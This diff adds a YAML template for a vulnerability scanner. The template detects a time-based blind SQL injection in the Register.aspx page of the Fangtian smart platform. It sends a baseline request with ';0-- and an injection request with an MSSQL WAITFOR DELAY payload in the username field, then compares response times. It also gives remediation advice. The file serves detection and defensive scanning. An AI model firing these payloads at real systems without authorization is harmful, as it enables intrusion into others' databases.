@@ -1,0 +1,82 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0993
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Register.aspx
+    Headers: |-
+      Cookie: ASP.NET_SessionId=tsyccneelqr3pqj2vu52vyvy; comNumber=wbs
+      Content-Type: application/x-www-form-urlencoded
+    PostData: __VIEWSTATE=3ntziJc0CQqGuZ1LEA6APi7QfTRIk%2F2MZsEouUkCglQI47i%2F19dDlms7qw9bl5FRJgssLCII7kbinC40PfyYBPna2qBQwNX4wOuJOWXugVK%2FAJ5LOz1%2FKLHiRO6hRGV9hLrNiBQHpyPr6olAiOR%2Byeqk5QljNnoNVrSS2GbobJ81Pz7sibDNa%2BPy1hI0gzwt%2Fi1KQ6Dna2LL5eMvNS3%2BwKqM1Gn9SXfcxOkxtbsQk5zJ04YRj3AeIQzL1lWVYfZEyvQ0Fg%3D%3D&__VIEWSTATEGENERATOR=799CC77D&companyname=wbs&contactor=xxy&username=19581549399';0--&pwd=123456&pwdconfirm=123456&tb_username=19581549399%3Awbs%3Axxy&tb_code=&btn_Ok=%E6%B3%A8+%E5%86%8C
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /Register.aspx
+    Headers: |-
+      Cookie: ASP.NET_SessionId=tsyccneelqr3pqj2vu52vyvy; comNumber=wbs
+      Content-Type: application/x-www-form-urlencoded
+    PostData: __VIEWSTATE=3ntziJc0CQqGuZ1LEA6APi7QfTRIk%2F2MZsEouUkCglQI47i%2F19dDlms7qw9bl5FRJgssLCII7kbinC40PfyYBPna2qBQwNX4wOuJOWXugVK%2FAJ5LOz1%2FKLHiRO6hRGV9hLrNiBQHpyPr6olAiOR%2Byeqk5QljNnoNVrSS2GbobJ81Pz7sibDNa%2BPy1hI0gzwt%2Fi1KQ6Dna2LL5eMvNS3%2BwKqM1Gn9SXfcxOkxtbsQk5zJ04YRj3AeIQzL1lWVYfZEyvQ0Fg%3D%3D&__VIEWSTATEGENERATOR=799CC77D&companyname=wbs&contactor=xxy&username=19581549399';WAITFOR DELAY '0:0:8'--&pwd=123456&pwdconfirm=123456&tb_username=19581549399%3Awbs%3Axxy&tb_code=&btn_Ok=%E6%B3%A8+%E5%86%8C
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 7000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 方天云智慧平台系统 Register SQL注入漏洞
+    Description: |-
+      body="AjaxMethods.asmx/GetCompanyItem"
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MSSQL WAITFOR 延时 8 秒；注入趟耗时 ≥ 基线 + 7000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: body="AjaxMethods.asmx/GetCompanyItem"
+  en:
+    Name: Fangtian SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MSSQL WAITFOR delay of 8 s; >= baseline + 7000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Fangtian
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
